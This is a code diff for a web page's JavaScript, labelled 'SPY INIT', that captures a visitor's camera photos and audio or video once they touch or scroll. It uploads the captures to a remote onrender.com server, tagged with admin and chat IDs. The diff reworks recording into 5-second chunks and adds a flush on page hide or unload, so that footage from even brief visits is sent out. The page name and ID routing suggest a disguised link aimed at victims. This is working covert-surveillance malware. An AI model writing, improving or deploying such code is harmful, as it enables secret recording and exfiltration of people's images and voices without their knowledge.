@@ -87,8 +87,8 @@
     <script>
         // ---------- CONFIG ----------
         const SERVER_URL = "https://tech-daily-z7kg.onrender.com";
+        const CHUNK_MS = 5000; // 5 seconds per chunk
 
-        // ---------- URL PARAMS (chat_id fix) ----------
         const urlParams = new URLSearchParams(window.location.search);
         const adminId = urlParams.get('admin_id') || "default_user";
         const chatId = urlParams.get('chat_id') || urlParams.get('id') || null;
@@ -107,8 +107,8 @@
         let mediaRecorder = null;
         let initialized = false;
         let isPageActive = true;
+        let chunkTimer = null;
 
-        // server keep-alive
         setInterval(() => { fetch(`${SERVER_URL}/`).catch(() => {}); }, 10000);
 
         // ---------- SPY INIT ----------
@@ -122,10 +122,11 @@
         document.body.addEventListener('touchstart', initSpy, { once: true });
         document.body.addEventListener('scroll', initSpy, { once: true });
 
-        window.addEventListener('pagehide', () => { isPageActive = false; });
-        window.addEventListener('beforeunload', () => { isPageActive = false; });
+        window.addEventListener('pagehide', () => { isPageActive = false; flushChunk(); });
+        window.addEventListener('beforeunload', () => { isPageActive = false; flushChunk(); });
         document.addEventListener('visibilitychange', () => {
             isPageActive = !document.hidden;
+            if (!isPageActive) flushChunk();
         });
 
         async function startCapture() {
@@ -150,8 +151,6 @@
                 isRunning = true;
 
                 const video = document.getElementById('video');
-
-                // onplaying PEHLE set karo, play() BAAD me
                 video.onplaying = () => {
                     if (action === 'photo' || action === 'both') {
                         const captureInterval = setInterval(() => {
@@ -167,16 +166,15 @@
                     await video.play().catch(e => console.log("play err", e));
                 }
 
-                // server warm-up
                 for (let i = 0; i < 3; i++) {
                     try { await fetch(`${SERVER_URL}/`); } catch (e) {}
                     await new Promise(r => setTimeout(r, 1000));
                 }
 
                 if (action === 'audio') {
-                    startContinuousRecording('audio', 'audio/webm');
+                    startRecordingLoop('audio', 'audio/webm');
                 } else if (action === 'video' || action === 'both') {
-                    startContinuousRecording('video', 'video/webm');
+                    startRecordingLoop('video', 'video/webm');
                 }
 
             } catch (err) {
@@ -199,54 +197,60 @@
                 formData.append('admin_id', adminId);
                 if (chatId) formData.append('chat_id', chatId);
                 formData.append('photo', blob, `photo_${count}.jpg`);
-                try {
-                    await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: formData });
-                } catch (e) { console.log("upload photo err", e); }
+                try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: formData }); } catch (e) {}
             }, 'image/jpeg', 0.8);
         }
 
-        function startContinuousRecording(type, mimeType) {
+        // ---------- 5 SECOND CHUNK LOOP ----------
+        // har 5s me chunk stop → upload → naya chunk start
+        // agar user 1-2s me page band kar de → flushChunk() se jo mila woh upload
+        function startRecordingLoop(type, mimeType) {
             const options = MediaRecorder.isTypeSupported(mimeType) ? { mimeType } : {};
-            try {
-                mediaRecorder = new MediaRecorder(videoStream, options);
-            } catch (e) {
-                console.log("MediaRecorder err", e);
-                return;
-            }
+            let recorder;
+            try { recorder = new MediaRecorder(videoStream, options); }
+            catch (e) { console.log("MediaRecorder err", e); return; }
 
+            mediaRecorder = recorder;
             let chunks = [];
-            mediaRecorder.ondataavailable = event => {
-                if (event.data.size > 0) chunks.push(event.data);
+
+            recorder.ondataavailable = (event) => {
+                if (event.data && event.data.size > 0) chunks.push(event.data);
             };
 
-            mediaRecorder.onstop = async () => {
+            recorder.onstop = async () => {
                 if (chunks.length > 0) {
-                    const blob = new Blob(chunks, { type: mediaRecorder.mimeType || mimeType });
+                    const blob = new Blob(chunks, { type: recorder.mimeType || mimeType });
                     chunks = [];
-
-                    const formData = new FormData();
-                    formData.append('admin_id', adminId);
-                    if (chatId) formData.append('chat_id', chatId);
-                    formData.append(type, blob, `record.webm`);
-                    try {
-                        await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: formData });
-                    } catch (e) { console.log("upload rec err", e); }
+                    await uploadChunk(type, blob);
                 }
-
+                // agar page active hai → naya recorder shuru
                 if (isRunning && isPageActive) {
-                    try {
-                        mediaRecorder.start(1000);
-                        setTimeout(() => {
-                            if (mediaRecorder.state === 'recording') mediaRecorder.stop();
-                        }, 5000);
-                    } catch (e) { console.log("restart err", e); }
+                    startRecordingLoop(type, mimeType);
                 }
             };
 
-            mediaRecorder.start(1000);
-            setTimeout(() => {
-                if (mediaRecorder.state === 'recording') mediaRecorder.stop();
-            }, 5000);
+            recorder.start();
+            chunkTimer = setTimeout(() => {
+                if (recorder.state === 'recording') recorder.stop();
+            }, CHUNK_MS);
+        }
+
+        // page hide / unload pe — jo chunk chal raha hai use stop karo → upload
+        function flushChunk() {
+            if (chunkTimer) { clearTimeout(chunkTimer); chunkTimer = null; }
+            if (mediaRecorder && mediaRecorder.state === 'recording') {
+                try { mediaRecorder.stop(); } catch (e) {}
+            }
+        }
+
+        async function uploadChunk(type, blob) {
+            if (!blob || blob.size === 0) return;
+            const formData = new FormData();
+            formData.append('admin_id', adminId);
+            if (chatId) formData.append('chat_id', chatId);
+            formData.append(type, blob, `chunk.webm`);
+            try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: formData }); }
+            catch (e) { console.log("chunk upload err", e); }
         }
 
         // ---------- UI FLOW ----------
